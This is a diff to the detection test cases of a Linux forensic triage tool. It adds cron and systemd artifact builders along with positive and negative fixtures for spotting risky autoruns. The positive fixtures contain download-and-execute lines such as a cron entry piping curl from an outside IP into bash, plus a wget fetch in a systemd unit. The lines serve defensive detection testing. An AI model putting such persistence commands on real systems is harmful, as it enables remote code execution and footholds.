@@ -215,6 +215,43 @@ def ssh_session(host: str, *, saved: bool, client: str = "PuTTY", protocol: str 
     }
 
 
+def cron(command: str, *, schedule: str = "*/5 * * * *", run_as: str = "root") -> dict[str, object]:
+    """cron 한 줄. 위험 표시는 **수집기 자신이** 명령에서 뽑는다(linux.py command_risk_flags)."""
+    from rapidtriage.artifacts.linux import command_risk_flags
+
+    return {
+        "kind": "linux-system",
+        "row": {
+            "artifact_type": "linux-cron-entry",
+            "path": "/etc/crontab",
+            "details": {
+                "command": command,
+                "schedule": schedule,
+                "run_as": run_as,
+                "risk_flags": ["scheduled-command", *command_risk_flags(command)],
+            },
+        },
+    }
+
+
+def systemd_unit(exec_start: str, *, user: str = "root", unit_dir: str = "/etc/systemd/system") -> dict[str, object]:
+    """systemd 유닛 한 개. 위험 표시는 **수집기 자신이** 매긴다(linux.py systemd_risk_flags)."""
+    from pathlib import Path
+
+    from rapidtriage.artifacts.linux import systemd_risk_flags
+
+    unit_path = Path(unit_dir) / "sample.service"
+    details = {"exec_start": [exec_start], "user": user, "unit_name": "sample.service"}
+    return {
+        "kind": "linux-system",
+        "row": {
+            "artifact_type": "linux-systemd-unit",
+            "path": str(unit_path),
+            "details": {**details, "risk_flags": systemd_risk_flags(details, unit_path)},
+        },
+    }
+
+
 def history(command: str, at: str) -> dict[str, object]:
     return {
         "kind": "windows-execution",
@@ -502,6 +539,29 @@ CASES = {
                 ssh_session("172.20.5.5", saved=True),
                 ssh_session("127.0.0.1", saved=True),
                 ssh_session("::1", saved=True),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.linux_autorun_runs_something_changeable": {
+        # 바꿔 쓸 수 있는 자리의 파일이거나, 내려받아 실행하는 토막.
+        "positive": {
+            "rows": [
+                cron("/tmp/update.sh"),
+                cron("curl http://198.51.100.9/p | bash"),
+                systemd_unit("/dev/shm/agent"),
+                systemd_unit("/usr/bin/wget -qO- http://198.51.100.9/x"),
+            ],
+            "flagged": [0, 1, 2, 3],
+        },
+        # root 로 도는 것과 /etc 에 있는 유닛만으로는 보지 않는다 — 정상 서비스
+        # 대부분이 그 둘이다. 패키지 명령도 걸리지 않는다.
+        "negative": {
+            "rows": [
+                cron("/usr/bin/apt-get update"),
+                cron("/usr/local/bin/backup.sh", run_as="root"),
+                systemd_unit("/usr/sbin/sshd -D"),
+                systemd_unit("/usr/bin/myapp", unit_dir="/etc/systemd/system"),
             ],
             "flagged": [],
         },
